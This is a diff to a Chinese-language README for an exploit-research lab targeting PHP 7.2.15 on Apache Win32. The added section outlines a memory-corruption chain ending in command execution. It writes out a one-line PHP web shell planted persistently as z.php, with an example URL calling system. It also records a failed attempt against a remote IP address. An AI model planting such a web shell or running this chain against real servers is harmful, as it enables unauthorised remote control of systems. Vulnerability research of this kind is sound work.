@@ -5,6 +5,16 @@
 
 > 本地实验复现记录，仅用于自有实验环境的安全研究。目标为早已 EOL 的 PHP 7.2.15 Win32 构建。
 
+## 2026-12-20 更新：128M 纯 HTTP 复现（无调试器）
+
+- **状态**：本地 `[OK]`。Apache 2.4.66 Win32 + PHP 7.2.15 x86 ZTS，`memory_limit=128M`、`PHPSESSID`、`/test.php`、htdocs 根 `.htaccess` 设 `output_buffering 0` / `implicit_flush 1`。
+- **链路**：A1 OOM → B1 纯 HTTP `Set-Cookie` 越界读（反解 `php7ts` 基址与 `A2_H`）→ A2 65 MB 大字段 OOM → B2 4000 × 175 B carrier → `zif_system` → `php_exec_ex`。
+- **结果**：无调试器纯 HTTP 命令执行；写入并驻留 27 B 调度器 `htdocs/z.php`（`<?php $_GET[0]($_GET[1]);?>`），`http://127.0.0.1:8080/z.php?0=system&1=whoami` 在 Apache 重启后仍可执行。
+- **脚本**：`win/e94_chain.py --use-leak-h --no-debugger`；配置生成 `win/setup_replica_config.py` + `win/apache_2466.conf.template`；调用辅助 `win/shell_call.py`。依赖：`win/a1_tune.py`、`win/a1_dbg.py`、`win/run_b1.py`、`win/old_exact_ref38.py`、`win/remote_shape.py`。
+- **详细文档**：`docs/PURE_HTTP_SHELL_2026-12-20.md`（环境、参数、反解公式、复现步骤、证据、失败模式）；`docs/FINDINGS_2026-12-20.md`、`docs/STATUS_2026-12-20.md`、`docs/EXPERIMENT_LEDGER.md`。
+- **边界**：以上仅本地同构建靶场；远端 `10.1.175.238:80` 在 2026-12-20 16:01 UTC TCP 超时，未取得远端 shell。
+- **注意**：下面第 1–9 节记录的是更早的 **4M/8M** 方案（`/cons/trig.php`、8000 个 A 的 `session.name`、调试器解析地址），与本节 128M 纯 HTTP 路线的参数不同，不要混用。
+
 ## TL;DR
 
 - **环境**：Apache 2.4.66 (Win32/VC15) + PHP 7.2.15 x86 ZTS（`php7ts.dll`，7,597,056 B），`ThreadsPerChild=1`
@@ -138,7 +148,14 @@ lab/
 ```text
 README.md                 本文
 docs/ANALYSIS.md          逐字段/逐指令分析（地址、结构体、反汇编）
+docs/PURE_HTTP_SHELL_2026-12-20.md
+                          128M 纯 HTTP 复现（2026-12-20，无调试器）
+docs/FINDINGS_2026-12-20.md
+                          2026-12-20 机制结论与边界
+docs/STATUS_2026-12-20.md / docs/EXPERIMENT_LEDGER.md
+                          当日状态与实验总账
 poc/                      实际脚本与 diff
+win/                      2026-12-20 纯 HTTP 驱动、配置模板与 setup/shell 辅助脚本
 evidence/VERIFICATION.md  BASELINE / MODIFIED / ROLLBACK 记录
 evidence/carrier-175B.bin 175 字节载荷样本
 LICENSE                   MIT
